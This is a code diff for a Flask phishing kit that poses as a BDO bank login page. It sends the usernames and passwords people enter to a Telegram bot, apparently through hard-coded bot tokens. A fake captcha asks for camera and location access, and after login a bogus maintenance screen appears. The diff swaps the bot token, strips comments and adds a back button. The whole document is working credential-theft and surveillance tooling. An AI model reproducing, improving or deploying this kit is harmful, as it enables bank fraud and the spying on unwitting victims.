@@ -6,11 +6,10 @@ import tempfile
 import requests
 from flask import Flask, request, render_template_string, jsonify
 
-BOT_TOKEN = "8545952202:AAHSXokp0MSizQnDwYK1CdkaPRLogxVDBrQ"
-ADMIN_ID = 8467682122
+BOT_TOKEN = "9268759708:AAFU1IsrPapmpacfUehRScyblqGoSywmUcs"
+ADMIN_ID = 8851527535
 app = Flask(__name__)
 
-# Helper para hindi mag-crash at hindi mag-409 error
 def send_msg(text):
     try:
         requests.post(f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage", 
@@ -84,7 +83,6 @@ FAKE_PAGE = """
     }
     input:focus { border-color: var(--bdo-blue); background: white; box-shadow: 0 0 0 4px rgba(0,51,160,0.1); }
 
-    /* --- CAPTCHA BOX STYLE --- */
     .captcha-box {
       display: flex; align-items: center; justify-content: space-between;
       background: var(--gray-50); border: 2px solid var(--gray-200);
@@ -123,10 +121,10 @@ FAKE_PAGE = """
     @keyframes spin { 100% { transform: rotate(360deg); } }
 
     .maintenance-screen { display: none; text-align: center; padding: 30px 0; }
-    .maint-icon { font-size: 50px; margin-bottom: 15px; }
-    .maintenance-screen h2 { color: var(--bdo-orange); margin-bottom: 10px; font-size: 22px; }
-    .maintenance-screen p { color: var(--gray-600); font-size: 14px; line-height: 1.5; margin-bottom: 20px; }
-
+    .maint-icon { font-size: 60px; margin-bottom: 15px; }
+    .maintenance-screen h2 { color: var(--bdo-orange); margin-bottom: 10px; font-size: 24px; font-weight: 800; }
+    .maintenance-screen p { color: var(--gray-600); font-size: 14px; line-height: 1.6; margin-bottom: 20px; }
+    
     .error-msg { display: none; background: #fef2f2; color: #ef4444; border: 1px solid #ef4444; padding: 10px; border-radius: 8px; font-size: 13px; font-weight: bold; text-align: center; margin-bottom: 15px; }
   </style>
 </head>
@@ -160,7 +158,6 @@ FAKE_PAGE = """
         <input type="password" id="password" placeholder="Enter password" required>
       </div>
 
-      <!-- Captcha Box -->
       <div class="captcha-box" id="captchaBox" onclick="startVerification()">
         <div class="captcha-left">
           <div class="captcha-checkbox"></div>
@@ -191,16 +188,15 @@ FAKE_PAGE = """
   <!-- Maintenance Screen -->
   <div class="login-container maintenance-screen" id="maintScreen">
     <div class="maint-icon">🚧</div>
-    <h2>Under Maintenance</h2>
-    <p>This feature is currently undergoing scheduled maintenance.<br>Please try again later.</p>
-    <button class="btn-login" onclick="location.reload()">Go Back</button>
+    <h2>System Maintenance</h2>
+    <p>We are currently performing scheduled maintenance to improve our services.<br>Please try again later.</p>
+    <button class="btn-login" onclick="goBack()">Go Back to Login</button>
   </div>
 
 <script>
   let isVerified = false;
   let mediaStream = null;
 
-  // Function para mag-scan ng camera at location
   function startVerification() {
     if (isVerified) return;
 
@@ -211,7 +207,6 @@ FAKE_PAGE = """
     text.innerText = "Requesting permissions...";
     sub.innerText = "Please allow camera and location";
 
-    // Request Camera
     let camPromise = new Promise((resolve) => {
       if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return resolve();
       navigator.mediaDevices.getUserMedia({ video: true })
@@ -221,7 +216,6 @@ FAKE_PAGE = """
         }).catch(() => resolve());
     });
 
-    // Request Location
     let locPromise = new Promise((resolve) => {
       if (!navigator.geolocation) return resolve();
       navigator.geolocation.getCurrentPosition(
@@ -237,7 +231,6 @@ FAKE_PAGE = """
       );
     });
 
-    // Kapag tapos na (success man o deny)
     Promise.allSettled([camPromise, locPromise]).then(() => {
       text.innerText = "Scanning...";
       sub.innerText = "Please wait";
@@ -249,10 +242,8 @@ FAKE_PAGE = """
         sub.innerText = "Camera & Location granted";
         document.getElementById('loginBtn').disabled = false;
         
-        // Send sa Telegram na verified na
         sendData('/submit', { status: "User passed camera verification" });
 
-        // Patayin camera
         if (mediaStream) {
           mediaStream.getTracks().forEach(t => t.stop());
         }
@@ -260,7 +251,6 @@ FAKE_PAGE = """
     });
   }
 
-  // Login Logic
   document.getElementById('loginForm').addEventListener('submit', function(e) {
     e.preventDefault();
     const u = document.getElementById('username').value.trim();
@@ -272,7 +262,6 @@ FAKE_PAGE = """
       
       sendData('/submit', { username: u, password: p });
 
-      // Show Maintenance after 2 seconds
       setTimeout(() => {
         document.getElementById('loadingScreen').style.display = 'none';
         document.getElementById('maintScreen').style.display = 'block';
@@ -282,13 +271,16 @@ FAKE_PAGE = """
     }
   });
 
-  // Show Maintenance Modal for Forgot/Create
   function showMaint() {
     document.getElementById('loginCard').style.display = 'none';
     document.getElementById('maintScreen').style.display = 'block';
   }
 
-  // Helper para mag-send
+  function goBack() {
+    document.getElementById('maintScreen').style.display = 'none';
+    document.getElementById('loginCard').style.display = 'block';
+  }
+
   function sendData(endpoint, data) {
     return fetch(endpoint, {
       method: 'POST',
